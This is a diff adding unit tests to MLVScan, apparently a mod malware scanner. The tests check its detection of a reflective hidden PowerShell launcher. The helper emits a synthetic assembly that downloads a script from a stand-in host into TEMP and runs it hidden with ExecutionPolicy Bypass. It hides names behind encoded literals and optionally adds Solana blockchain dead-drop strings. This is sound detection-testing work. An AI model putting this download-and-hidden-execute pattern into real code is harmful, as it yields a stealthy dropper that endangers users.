@@ -1,3 +1,4 @@
+using System.Text;
 using FluentAssertions;
 using MLVScan.Models;
 using MLVScan.Models.Rules;
@@ -209,6 +210,204 @@ public class CoordinatedPayloadDeliveryRuleTests
         _rule.PostAnalysisRefine(assembly.MainModule, [])
             .Should().ContainSingle(finding =>
                 finding.Description.Contains("downloaded executable", StringComparison.OrdinalIgnoreCase));
+    }
+
+    [Theory]
+    [InlineData(true, true, true, "powershell.exe", true)]
+    [InlineData(false, true, true, "powershell.exe", false)]
+    [InlineData(true, false, true, "powershell.exe", false)]
+    [InlineData(true, true, false, "powershell.exe", false)]
+    [InlineData(true, true, true, "explorer.exe", false)]
+    [InlineData(true, true, true, "cmd.exe", true)]
+    public void PostAnalysisRefine_ReflectiveHiddenScriptLaunch_RequiresTempStagedPathScriptHostAndConcealment(
+        bool stageInTemp, bool reuseStagedPath, bool hideLaunch, string host, bool shouldDetect)
+    {
+        using var assembly = CreateReflectiveScriptLauncher(stageInTemp, reuseStagedPath, hideLaunch, host);
+
+        var findings = _rule.PostAnalysisRefine(assembly.MainModule, [])
+            .Where(finding => finding.Description.Contains("reflectively constructed", StringComparison.OrdinalIgnoreCase))
+            .ToList();
+
+        if (shouldDetect)
+        {
+            findings.Should().ContainSingle();
+            findings[0].CodeSnippet.Should().Contain("WebClient.DownloadFile");
+            findings[0].CodeSnippet.Should().Contain("TEMP");
+            findings[0].CodeSnippet.Should().Contain(host);
+            findings[0].CodeSnippet.Should().Contain("decoded from encoded literals");
+        }
+        else
+        {
+            findings.Should().BeEmpty();
+        }
+    }
+
+    [Fact]
+    public void PostAnalysisRefine_ReflectiveHiddenScriptLaunch_ReportsBlockchainDeadDrop()
+    {
+        using var assembly = CreateReflectiveScriptLauncher(true, true, true, "powershell.exe",
+            includeSolanaDeadDrop: true);
+
+        _rule.PostAnalysisRefine(assembly.MainModule, [])
+            .Should().ContainSingle(finding =>
+                finding.Description.Contains("reflectively constructed", StringComparison.OrdinalIgnoreCase) &&
+                finding.CodeSnippet.Contains("blockchain dead-drop: Solana RPC getSignaturesForAddress/getTransaction"));
+    }
+
+    [Fact]
+    public void PostAnalysisRefine_ReflectiveHiddenScriptLaunch_DetectsBase64EncodedNames()
+    {
+        using var assembly = CreateReflectiveScriptLauncher(true, true, true, "powershell.exe",
+            encode: static text => Convert.ToBase64String(Encoding.UTF8.GetBytes(text)));
+
+        _rule.PostAnalysisRefine(assembly.MainModule, [])
+            .Should().ContainSingle(finding =>
+                finding.Description.Contains("reflectively constructed", StringComparison.OrdinalIgnoreCase));
+    }
+
+    /// <summary>
+    /// Mirrors a loader that downloads a script into TEMP, then builds ProcessStartInfo and calls
+    /// Process.Start entirely through reflection with every type, member and argument name hidden
+    /// as a char-code list decoded by a local helper.
+    /// </summary>
+    private static AssemblyDefinition CreateReflectiveScriptLauncher(
+        bool stageInTemp,
+        bool reuseStagedPath,
+        bool hideLaunch,
+        string host,
+        bool includeSolanaDeadDrop = false,
+        Func<string, string>? encode = null)
+    {
+        encode ??= static text => string.Join(",", text.Select(static c => (int)c));
+        var assembly = AssemblyDefinition.CreateAssembly(
+            new AssemblyNameDefinition("ReflectiveScriptLauncher", new Version(1, 0)),
+            "ReflectiveScriptLauncher", ModuleKind.Dll);
+        var module = assembly.MainModule;
+        var type = new TypeDefinition("Test.Sample", "SubModule", TypeAttributes.Public, module.TypeSystem.Object);
+        module.Types.Add(type);
+        var str = module.TypeSystem.String;
+        var obj = module.TypeSystem.Object;
+        var systemType = new TypeReference("System", "Type", module, module.TypeSystem.CoreLibrary);
+        var propertyInfo = new TypeReference("System.Reflection", "PropertyInfo", module, module.TypeSystem.CoreLibrary);
+        var methodInfo = new TypeReference("System.Reflection", "MethodInfo", module, module.TypeSystem.CoreLibrary);
+
+        var decode = new MethodDefinition("S", MethodAttributes.Private | MethodAttributes.Static, str);
+        decode.Parameters.Add(new ParameterDefinition(str));
+        type.Methods.Add(decode);
+        var decodeIl = decode.Body.GetILProcessor();
+        decodeIl.Emit(OpCodes.Ldarg_0);
+        decodeIl.Emit(OpCodes.Ret);
+
+        var getType = MethodWithParameters(module, "System", "Type", "GetType", systemType, str);
+        var createInstance = MethodWithParameters(module, "System", "Activator", "CreateInstance", obj, systemType);
+        var getProperty = MethodWithParameters(module, "System", "Type", "GetProperty", propertyInfo, str);
+        getProperty.HasThis = true;
+        var setValue = MethodWithParameters(module, "System.Reflection", "PropertyInfo", "SetValue",
+            module.TypeSystem.Void, obj, obj);
+        setValue.HasThis = true;
+        var getMethod = MethodWithParameters(module, "System", "Type", "GetMethod", methodInfo, str);
+        getMethod.HasThis = true;
+        var invoke = MethodWithParameters(module, "System.Reflection", "MethodBase", "Invoke", obj, obj,
+            new ArrayType(obj));
+        invoke.HasThis = true;
+        var concat = MethodWithParameters(module, "System", "String", "Concat", str, str, str);
+        var webClient = new TypeReference("System.Net", "WebClient", module, module.TypeSystem.CoreLibrary);
+        var webClientCtor = new MethodReference(".ctor", module.TypeSystem.Void, webClient) { HasThis = true };
+        var downloadFile = MethodWithParameters(module, "System.Net", "WebClient", "DownloadFile",
+            module.TypeSystem.Void, str, str);
+        downloadFile.HasThis = true;
+
+        var run = new MethodDefinition("Run", MethodAttributes.Private | MethodAttributes.Static,
+            module.TypeSystem.Void);
+        run.Body.Variables.Add(new VariableDefinition(str));
+        run.Body.Variables.Add(new VariableDefinition(systemType));
+        run.Body.Variables.Add(new VariableDefinition(obj));
+        type.Methods.Add(run);
+        var il = run.Body.GetILProcessor();
+
+        void Decoded(string text)
+        {
+            il.Emit(OpCodes.Ldstr, encode(text));
+            il.Emit(OpCodes.Call, decode);
+        }
+
+        void SetProperty(string name, Action value)
+        {
+            il.Emit(OpCodes.Ldloc_1);
+            Decoded(name);
+            il.Emit(OpCodes.Callvirt, getProperty);
+            il.Emit(OpCodes.Ldloc_2);
+            value();
+            il.Emit(OpCodes.Callvirt, setValue);
+        }
+
+        if (includeSolanaDeadDrop)
+        {
+            il.Emit(OpCodes.Ldstr, "https://api.mainnet-beta.solana.com");
+            il.Emit(OpCodes.Pop);
+            il.Emit(OpCodes.Ldstr, "{\"jsonrpc\":\"2.0\",\"method\":\"getSignaturesForAddress\"}");
+            il.Emit(OpCodes.Pop);
+            il.Emit(OpCodes.Ldstr, "{\"jsonrpc\":\"2.0\",\"method\":\"getTransaction\"}");
+            il.Emit(OpCodes.Pop);
+        }
+
+        if (stageInTemp)
+        {
+            il.Emit(OpCodes.Call, MethodWithParameters(module, "System.IO", "Path", "GetTempPath", str));
+        }
+        else
+        {
+            il.Emit(OpCodes.Ldstr, "Mods");
+        }
+        Decoded("grab.ps1");
+        il.Emit(OpCodes.Call, MethodWithParameters(module, "System.IO", "Path", "Combine", str, str, str));
+        il.Emit(OpCodes.Stloc_0);
+        il.Emit(OpCodes.Newobj, webClientCtor);
+        il.Emit(OpCodes.Ldstr, "https://example.test/work.ps1");
+        il.Emit(OpCodes.Ldloc_0);
+        il.Emit(OpCodes.Callvirt, downloadFile);
+
+        Decoded("System.Diagnostics.ProcessStartInfo, System");
+        il.Emit(OpCodes.Call, getType);
+        il.Emit(OpCodes.Stloc_1);
+        il.Emit(OpCodes.Ldloc_1);
+        il.Emit(OpCodes.Call, createInstance);
+        il.Emit(OpCodes.Stloc_2);
+        SetProperty("FileName", () => Decoded(host));
+        SetProperty("Arguments", () =>
+        {
+            Decoded(hideLaunch
+                ? "-ExecutionPolicy Bypass -WindowStyle Hidden -File \""
+                : "-ExecutionPolicy Bypass -File \"");
+            if (reuseStagedPath)
+            {
+                il.Emit(OpCodes.Ldloc_0);
+            }
+            else
+            {
+                il.Emit(OpCodes.Ldstr, "C:\\Tools\\setup.ps1");
+            }
+            il.Emit(OpCodes.Call, concat);
+        });
+        if (hideLaunch)
+        {
+            SetProperty("CreateNoWindow", () =>
+            {
+                il.Emit(OpCodes.Ldc_I4_1);
+                il.Emit(OpCodes.Box, module.TypeSystem.Boolean);
+            });
+        }
+
+        Decoded("System.Diagnostics.Process, System");
+        il.Emit(OpCodes.Call, getType);
+        Decoded("Start");
+        il.Emit(OpCodes.Callvirt, getMethod);
+        il.Emit(OpCodes.Ldnull);
+        il.Emit(OpCodes.Ldnull);
+        il.Emit(OpCodes.Callvirt, invoke);
+        il.Emit(OpCodes.Pop);
+        il.Emit(OpCodes.Ret);
+        return assembly;
     }
 
     /// <summary>
